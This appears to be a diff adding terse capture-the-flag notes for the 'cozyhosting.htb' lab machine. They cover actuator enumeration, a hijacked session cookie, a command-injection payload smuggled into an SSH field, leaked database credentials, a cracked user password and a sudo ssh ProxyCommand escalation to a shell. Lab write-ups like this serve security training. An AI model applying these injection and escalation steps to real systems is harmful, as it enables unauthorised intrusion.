@@ -1,0 +1,24 @@
+http://cozyhosting.htb/login
+--> bootstrapmade | wordlist: springboot.txt
+
+[16:17:33] 200 -  634B  - /actuator
+[16:17:33] 200 -    5KB - /actuator/env
+[16:17:33] 200 -   15B  - /actuator/health
+[16:17:33] 200 -   10KB - /actuator/mappings
+[16:17:33] 200 -  348B  - /actuator/sessions
+[16:17:33] 200 -  124KB - /actuator/beans
+
+cookie: 562F655B595CB05754521B6243A39E50 : "kanderson"
+
+login: ssh
+payload: $(IFS=_;command="...";$command)
+db: postgresql
+name: postgres
+pass: Vg&nvzAQ7XxR
+$ psql -h 0.0.0.0 -p 5432 -U postgres
+# select * from users
+josh:manchesterunited
+
+josh$ sudo -l
+--> ssh
+jos$ sudo ssh -o Proxycommand=';sh 0<&2 1>&2' x
